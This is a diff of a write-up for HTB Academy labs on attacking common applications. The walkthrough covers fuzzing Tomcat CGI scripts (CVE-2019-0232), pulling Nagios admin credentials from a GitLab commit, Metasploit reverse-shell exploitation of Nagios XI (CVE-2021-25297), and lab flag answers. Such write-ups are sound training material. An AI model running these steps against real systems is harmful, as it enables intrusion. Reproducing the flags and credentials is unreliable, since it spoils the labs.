 ![Figure 108.5 — Lab execution and output verification (Page 108)](/assets/images/posts/htb-academy/attacking-common-applications/p108_05.jpg)
 *_Figure 108.5 — Lab execution and output verification (Page 108)_*
-
 
 
 ### Capstone: Skills Assessment
@@ -3064,9 +2812,6 @@ Method: see above.
 *_Figure 109.1 — Lab execution and output verification (Page 109)_*
 
 
-
-### section - this CVE-2019-0232 vulnerability
-
 > **Lab Question (Page 110)**: What version of the application is in use?
 >
 > **Flag / Answer**: `9.0.0.M1`
@@ -3076,7 +2821,6 @@ Method: see above.
 
 we enter in the URL:
 `http://<target-IP>:8080/`
-
 
 
 Question: Exploit the application to obtain a shell and submit the contents of
@@ -3092,7 +2836,6 @@ http://<target-IP>:8080/cgi/FUZZ.bat | grep 200
 ```
 
 
-
 Instead of 'welcome' last time – now the path to the 'bat' executable is cmd.
 Lets test it:
 
@@ -3105,9 +2848,6 @@ Lets test it:
 ![Figure 110.3 — Lab execution and output verification (Page 110)](/assets/images/posts/htb-academy/attacking-common-applications/p110_03.jpg)
 *_Figure 110.3 — Lab execution and output verification (Page 110)_*
 
-
-
-### Like last time, 'pwd' didn't work, and neither does 'set'
 
 There is 'bat' access.
 Like last time, 'pwd' didn't work, and neither does 'set':
@@ -3137,9 +2877,6 @@ to your 'ffuf' result. **
 *_Figure 111.2 — Lab execution and output verification (Page 111)_*
 
 
-
-### Lets confirm everything is in order with 'show options'
-
 Lets confirm everything is in order with 'show options':
 
 And when ready – enter 'run':
@@ -3162,7 +2899,6 @@ cat C:/Users/Administrator/Desktop/flag.txt
 
 ![Figure 112.4 — Lab execution and output verification (Page 112)](/assets/images/posts/htb-academy/attacking-common-applications/p112_04.jpg)
 *_Figure 112.4 — Lab execution and output verification (Page 112)_*
-
 
 
 ### Capstone: Skills Assessment
@@ -3202,9 +2938,6 @@ FUZZ.inlanefreight.local" -mc 200 -fl 923 -fs 0
 *_Figure 113.1 — Lab execution and output verification (Page 113)_*
 
 
-
-### encounter 'explore public projects', and we select it
-
 > **Lab Question (Page 114)**: What is the name of the public GitLab project?
 >
 > **Flag / Answer**: `Virtualhost`
@@ -3230,9 +2963,6 @@ revealed to us:
 ![Figure 114.3 — Lab execution and output verification (Page 114)](/assets/images/posts/htb-academy/attacking-common-applications/p114_03.jpg)
 *_Figure 114.3 — Lab execution and output verification (Page 114)_*
 
-
-
-### the readme
 
 > **Lab Question (Page 115)**: What is the FQDN of the third vhost?
 >
@@ -3261,9 +2991,6 @@ We add the domain we found on the IP in /etc/hosts:
 *_Figure 115.2 — Lab execution and output verification (Page 115)_*
 
 
-
-### and when inside the file we reconfigure
-
 > **Lab Question (Page 116)**: What application is running on this third vhost? (One word)
 >
 > **Flag / Answer**: `Nagios`
@@ -3282,9 +3009,6 @@ We add the domain we found on the IP in /etc/hosts:
 ![Figure 116.3 — Lab execution and output verification (Page 116)](/assets/images/posts/htb-academy/attacking-common-applications/p116_03.png)
 *_Figure 116.3 — Lab execution and output verification (Page 116)_*
 
-
-
-### The INSTALL commit's name looks interesting
 
 > **Lab Question (Page 117)**: What is the admin password to access this application?
 >
@@ -3321,9 +3045,6 @@ Sucsess, the credentials are "nagiosadmin:oilaKglm7M09@CPL&^lC"
 *_Figure 117.5 — Lab execution and output verification (Page 117)_*
 
 
-
-### On metasploit (msfconsole to start it) – we enter
-
 > **Lab Question (Page 118)**: Obtain reverse shell access on the target and submit the contents of the flag.txt file.
 >
 > **Flag / Answer**: `afe377683dce373ec2bf7eaf1e0107eb`
@@ -3352,9 +3073,6 @@ use 2
 *_Figure 118.2 — Lab execution and output verification (Page 118)_*
 
 
-
-### as usual
-
 now, the CVE the exploit is using is CVE-2021-25297 (here is another link)
 next we run
 ```bash
@@ -3382,9 +3100,6 @@ and when ready, hit 'run':
 *_Figure 119.3 — Lab execution and output verification (Page 119)_*
 
 
-
-### wide search, with the command
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -3403,7 +3118,6 @@ cat /usr/local/nagiosxi/html/admin/<prefix>_flag.txt
 
 ![Figure 120.2 — Lab execution and output verification (Page 120)](/assets/images/posts/htb-academy/attacking-common-applications/p120_02.jpg)
 *_Figure 120.2 — Lab execution and output verification (Page 120)_*
-
 
 
 ### Capstone: Skills Assessment
@@ -3434,9 +3148,6 @@ Looks interesting – lets open the folder:
 *_Figure 121.2 — Lab execution and output verification (Page 121)_*
 
 
-
-### Right click → open with → select notepad
-
 Now we are at the target folder, lets search the 'MultimasterAPI.dll';
 
 Right click → open with → select notepad:
@@ -3458,9 +3169,6 @@ Scrolling down we do see strings section:
 ![Figure 122.4 — Lab execution and output verification (Page 122)](/assets/images/posts/htb-academy/attacking-common-applications/p122_04.jpg)
 *_Figure 122.4 — Lab execution and output verification (Page 122)_*
 
-
-
-### We open the dll file in dnSpy
 
 Some of the strings are directly displayed, and some of them are displayed with
 a space between every character.
